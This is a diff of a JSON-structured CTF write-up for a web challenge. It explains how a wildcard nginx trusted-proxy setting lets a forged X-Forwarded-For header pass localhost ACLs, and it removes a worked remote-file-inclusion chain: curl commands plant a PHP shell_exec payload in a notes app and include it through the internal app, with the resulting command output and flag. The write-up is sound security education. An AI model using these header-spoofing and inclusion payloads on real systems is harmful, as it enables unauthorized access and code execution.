@@ -285,51 +285,6 @@
       "text": "Read that as what it literally declares: **every IPv4 and IPv6 address on earth is a trusted reverse proxy**, and nginx should believe the client address those \"proxies\" report in `X-Forwarded-For`. The result is that `$remote_addr` — the variable `allow`/`deny` compares against — is a value the client sends."
     },
     {
-      "type": "paragraph",
-      "text": "**The ordering is the part people get wrong.** nginx runs a request through phases:"
-    },
-    {
-      "type": "code",
-      "language": "text",
-      "code": "POST_READ -> SERVER_REWRITE -> FIND_CONFIG -> REWRITE -> PREACCESS -> ACCESS -> CONTENT\n                                                             |           |\n                                      ngx_http_realip_module +           |\n                                      writes $remote_addr := XFF value   |\n                                                                         |\n                                                 ngx_http_access_module +\n                                                 reads $remote_addr\n                                                 -> allow 127.0.0.1 matches"
-    },
-    {
-      "type": "paragraph",
-      "text": "`realip` runs at `PREACCESS`. `allow`/`deny` runs at `ACCESS`. By the time the ACL looks at `$remote_addr`, realip has **already** replaced it with the header value. The ACL is not bypassed around — it is evaluated correctly, against a forged input."
-    },
-    {
-      "type": "heading",
-      "level": 4,
-      "text": "Which header actually mattered"
-    },
-    {
-      "type": "paragraph",
-      "text": "The winning request carried both `X-Real-IP: 192.168.0.1` and `X-Forwarded-For: 127.0.0.1`. Only the second did anything: `real_ip_header` is set to `X-Forwarded-For`, so `X-Real-IP` is **inert on the way in**. It is only set on the way *out* (`proxy_set_header X-Real-IP $remote_addr`) — which means the forged address is also what the PHP backend sees as its client. If `php-app` had its own \"internal only\" check reading `X-Real-IP`, it would have trusted `127.0.0.1` too. One header, both layers."
-    },
-    {
-      "type": "heading",
-      "level": 4,
-      "text": "Which value nginx picks"
-    },
-    {
-      "type": "paragraph",
-      "text": "With a multi-value `X-Forwarded-For`, realip walks the list right-to-left and stops at the first address *not* in a `set_real_ip_from` range. With `0.0.0.0/0` trusted, nothing is ever untrusted, so it walks to the **leftmost** value. A single-valued header sidesteps the question entirely — send one address, get that address."
-    },
-    {
-      "type": "heading",
-      "level": 4,
-      "text": "The rate limit has the same hole"
-    },
-    {
-      "type": "code",
-      "language": "nginx",
-      "code": "limit_req_zone $binary_remote_addr zone=notes_limit:10m rate=60r/m;\nlimit_req_zone $binary_remote_addr zone=php_limit:10m   rate=60r/m;"
-    },
-    {
-      "type": "paragraph",
-      "text": "`60r/m` is 1 req/s. Same spoofed variable, so rotating `X-Forwarded-For` rotates the bucket and the limit evaporates. Not needed here, but if you ever have to fuzz through a config like this, that is your answer."
-    },
-    {
       "type": "note",
       "noteType": "danger",
       "text": "Outside CTF this is the same bug. `set_real_ip_from 0.0.0.0/0` is how \"admin panel restricted to localhost\" ends up reachable from the internet. The correct value is the *actual* CIDR of your load balancer, never a wildcard. If you read a config with a wildcard trusted-proxy range, treat every IP-based decision below it — ACLs, rate limits, geo rules, backend `if $remote_addr` checks — as attacker input."
@@ -561,38 +516,6 @@
       "type": "image",
       "src": "/screenshots/hidden/intended-rfi.svg",
       "alt": "The intended solve: outbound RFI is dead, so the notes app becomes the payload host and the include fetches it over the pod network."
-    },
-    {
-      "type": "code",
-      "language": "bash",
-      "code": "H=hidden-<id>.challs.alphabit.club:9305\n\n# 1. write the payload into a note on the PUBLIC app\ncurl -sk -X POST \"https://$H/create\" \\\n     --form-string 'content=<?php echo shell_exec(\"id\"); echo getenv(\"FLAG\"); ?>'\n# -> 302 Location: /note?note_id=a5550b35-1347-4511-8d79-9e9e5886a36f\n\n# 2. include it from the INTERNAL app, by its internal name\ncurl -sk \"https://$H/\" \\\n     -H 'Host: php.localhost' -H 'X-Forwarded-For: 127.0.0.1' \\\n     --get --data-urlencode \\\n     'page=http://notes-nginx-app/note?note_id=a5550b35-...&format=raw'"
-    },
-    {
-      "type": "paragraph",
-      "text": "The include goes out, asks the notes app for your note, gets `text/plain` back, and parses it as PHP:"
-    },
-    {
-      "type": "code",
-      "language": "text",
-      "code": "uid=10001 gid=10001 groups=10001\nphp-app-6464985498-hs4lw\nAlphactf{LFI_to_RFI_like_a_real_hacker!!!!!!!!!!}"
-    },
-    {
-      "type": "paragraph",
-      "text": "Code execution, not a file read. And `?page=/app/index.php` read back through the same sink confirms what line 189 actually is:"
-    },
-    {
-      "type": "code",
-      "language": "php",
-      "code": "include $page;"
-    },
-    {
-      "type": "note",
-      "noteType": "success",
-      "text": "**Why both solves land on the same flag.** The flag was in the PHP container's environment the whole time. The intended path *executes* code in that container, so `getenv(\"FLAG\")` returns it. Mine *read a file* in that container, and `/proc/self/environ` is that same environment on disk. Same secret, two different primitives — which is why the file read worked without the author ever planning for it."
-    },
-    {
-      "type": "paragraph",
-      "text": "The part worth keeping is the shape of it. A file inclusion with no egress looks dead. It is only dead if you assume the payload has to come from outside — and in a multi-container setup, anything that accepts your text and serves it back at a URL is a place to put code. A notes app, a paste feature, an avatar upload, a webhook log viewer. The `format=raw` parameter is not a bug on its own; it becomes one the moment something next door will `include()` a URL."
     }
   ]
 }
